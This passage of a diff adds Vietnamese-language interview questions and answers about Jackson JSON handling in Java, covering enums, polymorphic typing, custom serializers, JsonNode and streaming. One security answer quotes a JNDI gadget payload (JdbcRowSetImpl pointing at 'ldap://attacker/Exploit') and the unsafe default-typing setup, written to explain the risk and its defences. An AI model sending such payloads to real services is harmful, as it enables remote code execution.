+              private final String code;
+              OrderState(String code) { this.code = code; }
+              @JsonValue public String getCode() { return code; }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gắn `@JsonEnumDefaultValue` nhưng quên bật `READ_UNKNOWN_ENUM_VALUES_USING_DEFAULT_VALUE`":** Mặc định cờ này trên `ObjectMapper` đang **tắt (`false`)**! Nếu không bật lên, khi nhận `"BACKORDER"`, Jackson vẫn ném `InvalidFormatException` thay vì rơi về `UNKNOWN`.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ xác định khi nào sử dụng JsonValue và khi nào nên dùng bộ chuyển đổi tùy biến cho kiểu dữ liệu riêng ra sao?"
+        knowledge: "Tiêu chí chọn @JsonValue (đơn giản cho kiểu giá trị đơn ánh xạ 1-1 ra chuỗi/số nguyên thủy khi kết hợp @JsonCreator) so với viết StdSerializer/StdDeserializer tùy biến (khi cần logic định dạng phức tạp, cấu trúc nhiều trường hoặc xử lý lỗi/bối cảnh từ DeserializationContext)."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi dùng **`@JsonValue` + `@JsonCreator`** cho các Value Object đơn giản ánh xạ 1-1 ra một giá trị nguyên thủy (như `Email`, `OrderId`, `Enum`), và chỉ viết **`StdSerializer` / `StdDeserializer` tùy biến** khi cần kiểm soát định dạng phức tạp, cấu trúc nhiều trường, truy cập `SerializerProvider`/`DeserializationContext`, hoặc khi không thể sửa mã nguồn của lớp đích (thư viện bên thứ ba).
+
+          **2. Bảng so sánh `@JsonValue`/`@JsonCreator` vs Custom `StdSerializer`/`StdDeserializer`:**
+
+          | Tiêu chí | `@JsonValue` + `@JsonCreator` | Custom `StdSerializer` / `StdDeserializer` |
+          | :--- | :--- | :--- |
+          | **Độ đơn giản** | Rất gọn, đặt ngay trong lớp Value Object | Cần viết lớp riêng và đăng ký qua `SimpleModule` hoặc `@JsonSerialize` |
+          | **Áp dụng lớp bên thứ 3** | Không (phải sửa source của lớp đó) | **Có** (qua `SimpleModule` hoặc Mixin) |
+          | **Khả năng xử lý ngữ cảnh** | Hạn chế (không nhận `DeserializationContext` / `SerializerProvider`) | Đầy đủ (đọc attribute, config, báo lỗi kèm path qua context) |
+          | **Dạng đầu ra** | Phù hợp biểu diễn đơn giá trị (string/number) hoặc delegate object | Tùy biến mọi token streaming, làm phẳng nhiều trường, điều kiện động |
+
+          **3. Ví dụ minh họa cụ thể (`@JsonValue` + `@JsonCreator` cho Value Object `Email`):**
+          ```java
+          public record Email(@JsonValue String value) {
+              @JsonCreator(mode = JsonCreator.Mode.DELEGATING)
+              public Email {
+                  if (value == null || !value.contains("@")) throw new IllegalArgumentException("Email sai");
+                  value = value.trim().toLowerCase();
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gắn `@JsonValue` trên một field/method nhưng vẫn để lộ các getter khác cùng `@JsonCreator` sai mode":** Một lớp chỉ nên có tối đa 1 `@JsonValue`. Ngoài ra khi dùng với `record`, nhớ ghi rõ `@JsonCreator(mode = JsonCreator.Mode.DELEGATING)` để Jackson biết JSON đầu vào là chuỗi đơn `"a@b.com"` chứ không phải object `{"value":"a@b.com"}`.
+        readmeRelated:
+          anchorList: []
+  - groupID: 5
+    groupName: "Ánh xạ đa hình và kiểm soát bảo mật kiểu"
+    questions:
+      - index: 0
+        question: "Khi một thuộc tính là interface hoặc lớp trừu tượng, bạn sẽ thiết kế ánh xạ đa hình có phân biệt kiểu cụ thể như thế nào?"
+        knowledge: "Kỹ thuật ánh xạ đa hình an toàn với @JsonTypeInfo (chọn cơ chế định danh kiểu như PROPERTY/EXISTING_PROPERTY/WRAPPER_OBJECT, ví dụ trường 'type') kết hợp @JsonSubTypes đăng ký tường minh các lớp con cụ thể cho interface hoặc lớp trừu tượng."
+        answer: |
+          **1. Trả lời trực diện:**
+          Với thuộc tính kiểu `interface` hoặc `abstract class`, tôi dùng **`@JsonTypeInfo`** cấu hình trường phân biệt tường minh (như `use = Id.NAME, include = As.PROPERTY, property = "type"`) kết hợp **`@JsonSubTypes`** (hoặc `mapper.registerSubtypes(...)`) để liệt kê tường minh từng tên logic và lớp con cụ thể.
+
+          **2. Các lựa chọn định danh và chèn trường kiểu trong `@JsonTypeInfo`:**
+          - **`use = JsonTypeInfo.Id.NAME` (Khuyến nghị):** Dùng tên logic ổn định (`"CARD"`, `"BANK_TRANSFER"`) thay vì tên class Java (`Id.CLASS`), vừa an toàn bảo mật vừa cho phép refactor package/class Java thoải mái.
+          - **`include = As.PROPERTY` vs `As.EXISTING_PROPERTY`:** `PROPERTY` để Jackson tự chèn khóa `"type"` khi serialize; `EXISTING_PROPERTY` dùng khi bản thân lớp con đã có sẵn field `getType()` để tránh xuất trùng lặp 2 lần khóa `"type"`.
+          - **`defaultImpl`:** Có thể chỉ định lớp fallback (như `UnknownPaymentMethod.class`) nếu muốn forward compatibility khi gặp loại mới.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          @JsonTypeInfo(use = JsonTypeInfo.Id.NAME, include = JsonTypeInfo.As.PROPERTY, property = "method")
+          @JsonSubTypes({
+              @JsonSubTypes.Type(value = CardPayment.class, name = "CARD"),
+              @JsonSubTypes.Type(value = BankTransfer.class, name = "BANK")
+          })
+          public sealed interface PaymentDetail permits CardPayment, BankTransfer {}
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "trùng lặp khóa `property` khi `As.PROPERTY` đụng field `method` có sẵn trên class con":** Nếu class `CardPayment` cũng có getter `getMethod()`, Jackson với `As.PROPERTY` có thể xuất ra `{"method":"CARD","method":"CARD",...}`! Khi lớp con đã có sẵn field đó, hãy dùng `As.EXISTING_PROPERTY`.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ giải thích nguy cơ bảo mật khi cho phép dữ liệu đầu vào tự chọn lớp Java bất kỳ để deserialization ra sao?"
+        knowledge: "Lỗ hổng bảo mật Deserialization Gadget / RCE khi bật Default Typing hoặc @JsonTypeInfo(use = Id.CLASS / MINIMAL_CLASS) trên đầu vào không tin cậy: kẻ tấn công có thể chèn tên lớp bất kỳ trên classpath để kích hoạt chuỗi gadget nguy hiểm."
+        answer: |
+          **1. Trả lời trực diện:**
+          Nếu bật `DefaultTyping` hoặc dùng `@JsonTypeInfo(use = Id.CLASS / MINIMAL_CLASS)` trên dữ liệu không tin cậy, JSON đầu vào có thể **chỉ định tên bất kỳ lớp nào có mặt trên classpath** (kết hợp kiểu đích `Object`/`Serializable`), cho phép kẻ tấn công khởi tạo các **gadget class** kích hoạt kết nối mạng (SSRF/JNDI), đọc/ghi tệp hoặc thực thi mã từ xa (**RCE**).
+
+          **2. Cơ chế tấn công Jackson Polymorphic Deserialization (CVE kinh điển):**
+          - **Khai thác tên lớp (`@class`):** Payload giả mạo gửi `["com.sun.rowset.JdbcRowSetImpl", {"dataSourceName": "ldap://attacker/Exploit", "autoCommit": true}]`.
+          - **Chuỗi Gadget (Gadget Chains):** Khi Jackson gọi constructor mặc định và setter trên lớp gadget đó (`setDataSourceName`, `setAutoCommit`), setter âm thầm kích hoạt tra cứu JNDI/LDAP hoặc nạp lớp độc hại trước khi ứng dụng kịp sử dụng đối tượng!
+          - **Phạm vi ảnh hưởng:** Jackson dù có blocklist các lớp gadget đã biết (`SubTypeValidator`), danh sách denylist luôn chạy sau các gadget mới được phát hiện trên thư viện bên thứ ba.
+
+          **3. Ví dụ minh họa cụ thể (Cấu hình NGUY HIỂM cần cấm):**
+          ```java
+          // NGUY HIEM TUYET DOI tren du lieu khong tin cay:
+          // mapper.enableDefaultTyping(); (da deprecated va bi cam!)
+          // @JsonTypeInfo(use = JsonTypeInfo.Id.CLASS, property = "@class") private Object payload;
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "nghĩ rằng Jackson miễn nhiễm với lỗ hổng deserialization như `ObjectInputStream`":** Ở cấu hình mặc định (chỉ bind vào DTO/Record cụ thể), Jackson rất an toàn; nhưng ngay khi bật `activateDefaultTyping` không giới hạn hoặc dùng `Id.CLASS` với field kiểu `Object`, bề mặt tấn công RCE tương đương gadget chain sẽ mở ra ngay lập tức!
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ xây dựng danh sách các subtype được phép cho một mô hình đa hình để kiểm soát bề mặt tấn công như thế nào?"
+        knowledge: "Kiểm soát bề mặt tấn công đa hình bằng PolymorphicTypeValidator (BasicPolymorphicTypeValidator.builder().allowIfSubType(...).build()) kết hợp danh sách subtype cho phép tường minh (allowlist) và tuyệt đối tránh enableDefaultTyping() không giới hạn."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi khóa chặt bề mặt tấn công đa hình theo **mô hình Allowlist (chỉ cho phép những gì được liệt kê tường minh)**: ưu tiên dùng **`@JsonTypeInfo(use = Id.NAME)` + `@JsonSubTypes`** (không bao giờ truyền tên class trên wire), và nếu buộc phải dùng `activateDefaultTyping` cho kiểu cơ sở thì bắt buộc truyền **`BasicPolymorphicTypeValidator`** giới hạn chính xác base type và package/lớp con được phép.
+
+          **2. Hai lớp phòng thủ đa hình chuẩn trong Jackson:**
+          - **Lớp 1 — Tách biệt định danh logic (`Id.NAME` + `@JsonSubTypes`):** Đầu vào JSON chỉ chứa `"type": "CARD"` (không chứa tên class Java). Kẻ tấn công không thể tự chèn tên lớp ngoài danh sách `@JsonSubTypes`.
+          - **Lớp 2 — `PolymorphicTypeValidator` (Allowlist ở mức `ObjectMapper`):** Dùng `BasicPolymorphicTypeValidator.builder()` kết hợp `.allowIfBaseType(...)` và `.allowIfSubType("com.example.api.model.")` — từ chối mặc định mọi lớp thuộc `java.lang.Object` hay thư viện ngoài classpath (`LaissezFaireSubTypeValidator` chỉ dùng cho dữ liệu nội bộ tin cậy tuyệt đối như cache local an toàn).
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          PolymorphicTypeValidator ptv = BasicPolymorphicTypeValidator.builder()
+              .allowIfBaseType(DomainEvent.class)
+              .allowIfSubType("com.example.billing.events.")
+              .build();
+
+          ObjectMapper safePolyMapper = JsonMapper.builder()
+              .polymorphicTypeValidator(ptv)
+              .build();
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "dùng `LaissezFaireSubTypeValidator.instance` để dập cảnh báo compile khi nâng cấp lên Jackson 2.10+ với `activateDefaultTyping`":** `LaissezFaireSubTypeValidator` chính là tắt kiểm tra allowlist và mở toang lỗ hổng RCE! Luôn dùng `BasicPolymorphicTypeValidator` với prefix package DTO hẹp nhất có thể (hoặc tốt nhất là dùng `Id.NAME` + `@JsonSubTypes`).
+        readmeRelated:
+          anchorList: []
+  - groupID: 6
+    groupName: "Tùy biến JsonSerializer, JsonDeserializer và Module"
+    questions:
+      - index: 0
+        question: "Bạn sẽ quyết định viết JsonSerializer tùy biến khi biểu diễn mặc định của một đối tượng không phù hợp dựa trên yếu tố gì?"
+        knowledge: "Các trường hợp cần viết JsonSerializer/StdSerializer tùy biến: định dạng xuất đặc thù không thể biểu diễn bằng @JsonFormat, ẩn/biến đổi có điều kiện theo ngữ cảnh SerializerProvider, làm phẳng cấu trúc phức tạp hoặc tối ưu ghi trực tiếp qua JsonGenerator."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi chỉ viết **`StdSerializer<T>` tùy biến** khi các cơ chế có sẵn (`@JsonValue`, `@JsonFormat`, `@JsonProperty`) không đáp ứng được — cụ thể là khi cần **biến đổi cấu trúc lồng nhau/làm phẳng đa trường**, **che hoặc biến đổi giá trị dựa trên ngữ cảnh `SerializerProvider`**, hoặc **tối ưu ghi trực tiếp token streaming qua `JsonGenerator`**.
+
+          **2. Bốn yếu tố quyết định cần viết `StdSerializer<T>`:**
+          - **Định dạng đặc thù hoặc làm phẳng nhiều trường:** Ví dụ gộp `Money(amount, currency)` thành `"150000 VND"` hoặc trải phẳng một đối tượng lồng nhau ra các khóa cùng cấp.
+          - **Đọc ngữ cảnh từ `SerializerProvider` / `ContextualSerializer`:** Cần ẩn hoặc mask dữ liệu tùy thuộc vào thuộc tính ngữ cảnh hoặc annotation trên từng field (chẳng hạn `@MaskSensitive(visibleTail = 4)`).
+          - **Không thể sửa mã nguồn của lớp đích:** Khi serialize lớp thuộc thư viện ngoài JDK/3rd-party.
+          - **Hiệu năng cực cao trên kiểu dữ liệu nóng:** Ghi trực tiếp qua `JsonGenerator` tránh tạo đối tượng trung gian.
+
+          **3. Ví dụ minh họa cụ thể (`StdSerializer` cho kiểu `Money`):**
+          ```java
+          public class MoneyPlainSerializer extends StdSerializer<Money> {
+              public MoneyPlainSerializer() { super(Money.class); }
+              @Override
+              public void serialize(Money value, JsonGenerator gen, SerializerProvider prov) throws IOException {
+                  gen.writeStartObject();
+                  gen.writeStringField("amount", value.amount().toPlainString());
+                  gen.writeStringField("currency", value.currency());
+                  gen.writeEndObject();
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "quên viết cân bằng `writeStartObject()` / `writeEndObject()` hoặc xử lý `null`":** Khi gọi qua `StdSerializer`, trường `null` mặc định được Jackson xử lý trước khi gọi `serialize()`, nhưng nếu tự gọi serializer lồng nhau hoặc dùng `nullValueSerializer` cần kiểm tra `value == null` → `gen.writeNull()`, và luôn đảm bảo đóng ngoặc JSON cân đối trong mọi nhánh `if/else`.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ viết JsonDeserializer tùy biến theo cách nào để xác thực đầu vào và báo lỗi có ngữ cảnh?"
+        knowledge: "Quy trình viết JsonDeserializer/StdDeserializer tùy biến đúng chuẩn: đọc qua JsonParser/JsonNode, kiểm tra loại token/kiểu dữ liệu hợp lệ, ném/báo lỗi qua DeserializationContext.weirdStringException hoặc handleUnexpectedToken để giữ nguyên đường dẫn thuộc tính và ngữ cảnh lỗi."
+        answer: |
+          **1. Trả lời trực diện:**
+          Khi viết **`StdDeserializer<T>`**, tôi kiểm tra loại token JSON (`JsonToken`) ngay trên `JsonParser` (hoặc đọc `JsonNode` đối với object phức tạp), và luôn **báo lỗi thông qua `DeserializationContext`** (`handleUnexpectedToken`, `weirdStringException`, `reportInputMismatch`) thay vì tự ném `RuntimeException` thô để Jackson giữ nguyên **đường dẫn thuộc tính (`JsonMappingException.getPath()`)**.
+
+          **2. Quy trình viết `StdDeserializer` đúng chuẩn:**
+          - **Bước 1 — Kiểm tra token đầu vào:** Xác minh `p.currentToken()` có đúng kiểu mong đợi không (`JsonToken.VALUE_STRING`, `JsonToken.START_OBJECT`, ...); nếu sai gọi `ctxt.handleUnexpectedToken(handledType(), p)`.
+          - **Bước 2 — Đọc & Chuẩn hóa / Xác thực định dạng:** Kiểm tra tiền điều kiện; nếu chuỗi không hợp lệ gọi `ctxt.weirdStringException(rawText, handledType(), "...")` hoặc `ctxt.reportInputMismatch(...)`.
+          - **Bước 3 — Không giữ mutable state:** `StdDeserializer` được cache và dùng chung đa luồng; mọi cấu hình theo field phải triển khai `ContextualDeserializer` trả về instance mới trong `createContextual(...)`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          public class OrderIdDeserializer extends StdDeserializer<OrderId> {
+              public OrderIdDeserializer() { super(OrderId.class); }
+              @Override
+              public OrderId deserialize(JsonParser p, DeserializationContext ctxt) throws IOException {
+                  if (!p.hasToken(JsonToken.VALUE_STRING)) {
+                      return (OrderId) ctxt.handleUnexpectedToken(OrderId.class, p);
+                  }
+                  String raw = p.getText().trim();
+                  if (!raw.matches("^ORD-[0-9]{6}$")) {
+                      throw ctxt.weirdStringException(raw, OrderId.class, "Phai khop dinh dang ORD-XXXXXX");
+                  }
+                  return new OrderId(raw);
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "ném `IllegalArgumentException` trực tiếp mà không đi qua `DeserializationContext`":** Khi ném ngoại lệ tùy ý không phải `JacksonException` trong `deserialize()`, một số global error handler không nhận ra đó là lỗi `400 Bad Request` ánh xạ JSON tại trường `items[2].orderId` mà trả nhầm `500 Internal Server Error`!
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ tổ chức đăng ký module tùy biến và bảo đảm cấu hình serializer không xung đột như thế nào?"
+        knowledge: "Đóng gói serializer/deserializer vào SimpleModule (hoặc Module riêng), quản lý thứ tự đăng ký trên ObjectMapper, tránh đăng ký trùng nhiều serializer cho cùng một kiểu và kiểm tra BeanSerializerModifier khi cần can thiệp hàng loạt."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi gom các serializer/deserializer liên quan vào một **`SimpleModule` có `ModuleId` và `Version` duy nhất** (tránh đăng ký rải rác từng chiếc), quản lý thứ tự đăng ký tập trung tại nơi build `ObjectMapper`, và dùng **`BeanSerializerModifier` / `ContextualSerializer`** khi cần mở rộng hành vi mặc định mà không ghi đè mất các serializer chuẩn.
+
+          **2. Quy tắc tổ chức Module Jackson tránh xung đột:**
+          - **Đặt `Module` ID định danh rõ ràng:** Override `getModuleName()` (hoặc truyền tên vào `new SimpleModule("BillingMoneyModule", Version.unknownVersion())`) để `mapper.getRegisteredModuleIds()` hiển thị rõ ràng và chống đăng ký trùng lặp (khi tắt `IGNORE_DUPLICATE_MODULE_REGISTRATIONS` hoặc kiểm tra danh sách module).
+          - **Thứ tự ưu tiên ghi đè:** Module đăng ký sau thường thắng nếu đăng ký cùng kiểu dữ liệu chính xác — do đó phải quản lý thứ tự `addModule(...)` tại duy nhất cấu hình trung tâm.
+          - **Khi cần sửa đổi nhẹ serializer mặc định thay vì thay thế toàn bộ:** Dùng `SimpleModule.setSerializerModifier(new BeanSerializerModifier() { ... })` để bọc thêm logic (như ẩn field nhạy cảm hoặc chỉnh sửa `BeanPropertyWriter`) mà vẫn giữ nguyên toàn bộ cơ chế reflection chuẩn của Jackson.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          SimpleModule domainModule = new SimpleModule("CoreDomainModule", new Version(1, 0, 0, null, "com.example", "core"))
+              .addSerializer(Money.class, new MoneyPlainSerializer())
+              .addDeserializer(OrderId.class, new OrderIdDeserializer());
+
+          ObjectMapper mapper = JsonMapper.builder()
+              .addModule(new JavaTimeModule())
+              .addModule(domainModule)
+              .build();
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "đăng ký `@JsonSerialize(using = ...)` trên class lẫn `addSerializer` trong `SimpleModule` với cấu hình khác nhau":** Annotation trực tiếp trên class/field luôn có độ ưu tiên cao hơn serializer trong `SimpleModule`. Khi gỡ lỗi, hãy kiểm tra cả annotation trên DTO lẫn danh sách module đã đăng ký.
+        readmeRelated:
+          anchorList: []
+  - groupID: 7
+    groupName: "Mô hình cây JsonNode và dữ liệu bán cấu trúc"
+    questions:
+      - index: 0
+        question: "Bạn sẽ lựa chọn sử dụng JsonNode khi cấu trúc JSON chưa cố định hoặc chỉ cần đọc một phần dữ liệu ra sao?"
+        knowledge: "Trường hợp phù hợp với Tree Model (JsonNode): payload có cấu trúc động/mở rộng tùy biến, chỉ cần trích xuất vài trường lồng sâu qua at('/a/b/0') (JSON Pointer), hoặc định tuyến/biến đổi JSON trung gian trước khi ánh xạ sang DTO."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi chọn **`JsonNode` (Tree Model)** khi cấu trúc JSON **biến thiên/bán cấu trúc** (như webhook đa đối tác, cấu hình động), khi chỉ cần **trích xuất vài giá trị lồng sâu qua JSON Pointer (`at("/a/b/0")`)** mà không muốn tạo cả chục lớp DTO trung gian, hoặc khi cần kiểm tra trường phân loại trước khi `treeToValue` sang DTO đích.
+
+          **2. Ba tình huống sử dụng `JsonNode` hiệu quả nhất:**
+          - **Trích xuất nhanh vài trường lồng sâu:** Dùng `root.at("/customer/address/city").asText()` (theo chuẩn RFC 6901 JSON Pointer) cực gọn và an toàn hơn chuỗi `get("customer").get("address")...`.
+          - **Payload đa hình hoặc định tuyến trung gian:** Đọc envelope JSON vào `JsonNode`, kiểm tra `eventType`, rồi gọi `mapper.treeToValue(node.get("data"), targetClass)` để ánh xạ nhánh `data` sang đúng DTO.
+          - **Biến đổi/vá JSON động (Patch/Enrich):** Thêm hoặc xóa một khóa metadata trong gateway/proxy trước khi chuyển tiếp sang downstream.
+
+          **3. Ví dụ minh họa cụ thể (JSON Pointer + `treeToValue`):**
+          ```java
+          JsonNode root = mapper.readTree(webhookJson);
+          String eventType = root.at("/header/eventType").asText("");
+          if ("PAYMENT_PAID".equals(eventType)) {
+              PaymentPaidDto paid = mapper.treeToValue(root.at("/payload"), PaymentPaidDto.class);
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "dùng `JsonNode` cho toàn bộ 100% API thay vì DTO vì lười định nghĩa class":** Code sẽ tràn ngập chuỗi magic string `"order_id"`, mất compile-time type safety, không tận dụng được Jakarta Validation, và rất dễ lỗi khi refactor tên trường. Với payload lớn hàng trăm MB cũng không nên dùng `readTree` vì tốn nhiều RAM heap.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ phân biệt ObjectNode, ArrayNode và các nút giá trị khi duyệt hoặc chỉnh sửa cây JSON như thế nào?"
+        knowledge: "Hệ thống phân cấp nút trong Jackson: ObjectNode (cặp khóa-giá trị có thể thay đổi put/remove), ArrayNode (danh sách có thứ tự), ValueNode (TextNode, IntNode, BooleanNode, NullNode) và phân biệt path() trả về MissingNode an toàn với get() có thể trả null."
+        answer: |
+          **1. Trả lời trực diện:**
+          `JsonNode` là lớp cơ sở bất biến về giao diện đọc (read-only view): **`ObjectNode`** (khả biến) biểu diễn `{...}` hỗ trợ `put`/`set`/`remove`, **`ArrayNode`** (khả biến) biểu diễn `[...]` hỗ trợ `add`/`insert`, còn **`ValueNode`** (`TextNode`, `IntNode`, `BooleanNode`, `NullNode`) biểu diễn lá bất biến. Khi duyệt cây, ưu tiên **`path()`** thay vì `get()` để tránh `NullPointerException`.
+
+          **2. Phân biệt các loại Node và phương thức duyệt an toàn:**
+          - **`ObjectNode` vs `ArrayNode`:** Ép kiểu hoặc kiểm tra `node.isObject()` / `node.isArray()` trước khi chỉnh sửa (`((ObjectNode) node).put("k", "v")`).
+          - **`ValueNode` & `NullNode`:** Chú ý `NullNode.instance` (tồn tại khóa với giá trị JSON `null`) khác với `MissingNode` (khóa không tồn tại); với `NullNode`, `isNull() == true` còn `isMissingNode() == false`.
+          - **`get(name)` vs `path(name)`:** `get("x")` trả về Java `null` nếu thiếu khóa (gọi tiếp `.get("y")` là nổ `NullPointerException`!), còn `path("x")` luôn trả về `MissingNode` (cho phép chuỗi `node.path("a").path("b").asText("default")`).
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          String city = root.path("shipping").path("city").asText("UNKNOWN"); // Khong bao gio NPE
+          if (root instanceof ObjectNode obj) {
+              obj.put("processedAt", Instant.now().toString());
+              ArrayNode tags = obj.putArray("tags");
+              tags.add("verified");
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "`node.get("phone").asText()` khi JSON là `{"phone": null}`":** `get("phone")` trả về `NullNode` (khác Java `null`!), và `NullNode.asText()` trong Jackson trả về **chuỗi `"null"`** (4 ký tự `'n','u','l','l'`) chứ không phải Java `null`! Phải kiểm tra `!node.isNull() && !node.isMissingNode()` hoặc dùng `asText(null)` (`NullNode.asText(null)` trả `null`).
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ kiểm tra việc chỉnh sửa JsonNode dùng chung có gây tác dụng phụ lên các phần xử lý khác như thế nào?"
+        knowledge: "Tính khả biến (mutability) của ObjectNode và ArrayNode: các nút con được chia sẻ theo tham chiếu nếu không deepCopy(), khiến thao tác sửa tại một nhánh xử lý làm thay đổi dữ liệu ở luồng/bước khác dùng chung cùng cây JsonNode."
+        answer: |
+          **1. Trả lời trực diện:**
+          Vì `ObjectNode` và `ArrayNode` là **khả biến (mutable)** và không thread-safe, mọi thao tác `put`/`remove` trên một cây `JsonNode` dùng chung đều **làm biến đổi trực tiếp dữ liệu ở mọi nơi khác đang giữ tham chiếu tới cây hoặc nút con đó**. Để kiểm tra và phòng tránh, tôi dùng **`deepCopy()`** trước khi chỉnh sửa và viết unit test đối chiếu snapshot bất biến của cây gốc.
+
+          **2. Cơ chế phát sinh tác dụng phụ & Cách phòng chống:**
+          - **Chia sẻ tham chiếu nông (`shallow copy` / gắn thẳng `node` con):** Nếu bạn gọi `copyObj.set("meta", originalNode.get("meta"))` rồi sửa `copyObj.get("meta")`, cả `originalNode` gốc cũng bị thay đổi theo vì trỏ cùng một `ObjectNode` con!
+          - **Giải pháp an toàn:** Luôn gọi `JsonNode isolated = original.deepCopy();` trước khi truyền vào nhánh xử lý có chỉnh sửa, hoặc chuyển sang DTO `record` bất biến ngay sau khi đọc.
+          - **Kiểm thử phát hiện mutation ngầm:** Trong unit test, tạo 2 bản đọc `original` và `snapshot = original.deepCopy()`, truyền `original` vào hàm xử lý, rồi assert `assertThat(original).isEqualTo(snapshot)`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          JsonNode before = sharedTemplate.deepCopy();
+          ObjectNode enriched = sharedTemplate.deepCopy(); // Tach ban sao doc lap truoc khi sua
+          enriched.put("env", "staging");
+          assertThat(sharedTemplate).isEqualTo(before); // Cay goc khong bi thay doi
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "dùng `ObjectNode` làm template cấu hình tĩnh (`static final`) rồi mỗi request lấy ra `.put(...)` trực tiếp":** Request trước vừa ghi `"userId": 1` lên template, request sau vừa đọc hoặc ghi đè `"userId": 2`, gây lỗi rò rỉ dữ liệu giữa các người dùng (cross-user data leak) và `ConcurrentModificationException`! Luôn `deepCopy()` từ template.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ quyết định chuyển từ mô hình cây sang DTO có kiểu khi schema dữ liệu dần ổn định ra sao?"
+        knowledge: "Lộ trình tiến hóa từ JsonNode sang DTO có kiểu: khi các trường cốt lõi đã ổn định cần kiểm tra kiểu tĩnh, tài liệu hóa hợp đồng và ràng buộc validation, giữ lại phần mở rộng động bằng @JsonAnyGetter/@JsonAnySetter hoặc một nhánh JsonNode con."
+        answer: |
+          **1. Trả lời trực diện:**
+          Khi các trường cốt lõi của payload đã ổn định và cần **an toàn kiểu tĩnh, Jakarta Validation và tài liệu hóa hợp đồng (OpenAPI)**, tôi chuyển sang **Typed DTO/Record** cho phần lõi, đồng thời giữ lại tính linh hoạt cho các trường mở rộng bằng **`@JsonAnySetter`/`@JsonAnyGetter`** hoặc một trường **`JsonNode extra`**.
+
+          **2. Lộ trình chuyển đổi từ `JsonNode` sang Typed DTO (Hybrid DTO):**
+          - **Dấu hiệu cần chuyển:** Code có nhiều đoạn `node.path("a").path("b").asInt()` lặp lại, hay gặp lỗi sai chính tả tên khóa hoặc cần `@NotNull`/`@Min` kiểm tra đầu vào.
+          - **Bước 1 — Đóng khung các trường cốt lõi thành DTO/Record:** Khai báo kiểu rõ ràng (`orderId`, `amount`, `createdAt`) với `@Valid` / Jackson annotations.
+          - **Bước 2 — Giữ phần mở rộng động (Hybrid Approach):**
+            - Nếu phần động nằm trong một nhánh con cố định (như `"attributes": { ... }`), khai báo `JsonNode attributes` hoặc `Map<String, Object> attributes` ngay trong DTO.
+            - Nếu các trường mở rộng nằm rải rác ở cấp gốc, dùng `@JsonAnySetter` + `@JsonAnyGetter` gom các trường chưa khai báo vào `Map<String, Object> extra`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          public class WebhookEventDto {
+              @NotBlank private String eventId;
+              @NotBlank private String eventType;
+              private JsonNode payload; // Phan noi dung thay doi tuy loai su kien
+              private final Map<String, Object> extensions = new LinkedHashMap<>();
+
+              @JsonAnySetter public void putExt(String k, Object v) { extensions.put(k, v); }
+              @JsonAnyGetter public Map<String, Object> getExtensions() { return extensions; }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gắn `@JsonAnySetter` vô tình làm vô hiệu `FAIL_ON_UNKNOWN_PROPERTIES`":** Khi DTO có `@JsonAnySetter`, mọi trường lạ đều được gom vào `Map` thay vì ném `UnrecognizedPropertyException`. Hãy cân nhắc chỉ dùng `@JsonAnySetter` ở nơi thực sự cần thiết kế mở rộng (extensible envelope) chứ không gắn đại trà lên mọi API Request DTO.
+        readmeRelated:
+          anchorList: []
+  - groupID: 8
+    groupName: "Streaming API với JsonParser và JsonGenerator"
+    questions:
+      - index: 0
+        question: "Bạn sẽ sử dụng JsonParser để đọc JSON lớn theo token mà không phải giữ toàn bộ tài liệu trong bộ nhớ như thế nào?"
+        knowledge: "Cơ chế đọc tuần tự hướng token (pull parsing) của JsonParser: duyệt từng JsonToken (START_OBJECT, FIELD_NAME, START_ARRAY...) và chỉ đọc từng phần tử mảng qua ObjectMapper.readValue(parser, Item.class) hoặc skipChildren() để giữ mức RAM hằng số O(1) với tệp JSON hàng trăm MB."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi mở **`JsonParser`** trực tiếp từ `InputStream` và duyệt tuần tự theo từng `JsonToken` (**pull parsing**); khi chạm tới mảng lớn (`START_ARRAY`), tôi đọc và xử lý từng phần tử một (kết hợp `mapper.readValue(parser, ItemDto.class)` hoặc `parser.skipChildren()` cho nhánh không cần thiết) để giữ mức tiêu thụ RAM ở hằng số `O(1)`.
+
